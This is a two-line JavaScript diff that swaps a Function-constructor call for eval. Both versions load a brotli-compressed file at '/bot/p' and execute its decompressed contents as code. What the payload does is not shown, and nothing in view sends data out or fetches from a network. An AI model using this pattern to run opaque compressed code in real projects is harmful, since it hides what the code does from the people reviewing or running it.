@@ -1,2 +1,2 @@
-import*as f from'fs';import*as z from'zlib';
-Function('f',z.brotliDecompressSync(f.readFileSync('/bot/p'))+'')(f)
+import f from'fs';import z from'zlib';
+eval(z.brotliDecompressSync(f.readFileSync('/bot/p'))+'')
